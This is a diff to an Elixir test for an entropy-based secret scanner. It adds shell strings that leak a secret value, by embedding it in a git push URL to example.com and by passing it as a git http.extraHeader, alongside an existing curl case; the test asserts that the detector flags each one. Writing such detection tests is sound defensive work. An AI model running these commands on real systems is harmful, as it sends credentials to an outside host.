@@ -173,6 +173,9 @@ defmodule ControlKeel.Scanner.EntropyTest do
             "S=#{@sha}; git status",
             "S=#{@sha}; git status; curl example.com/$S",
             "S=#{@sha}; git show $SHA",
+            "S=#{@sha}; git push https://user:$S@example.com/repo.git",
+            "S=#{@sha}; git config http.extraHeader $S",
+            "S=#{@sha}; git -c http.extraHeader=$S fetch",
             "API_KEY=#{@sha}; git show $API_KEY"
           ] do
         assert detect(content) != [], content
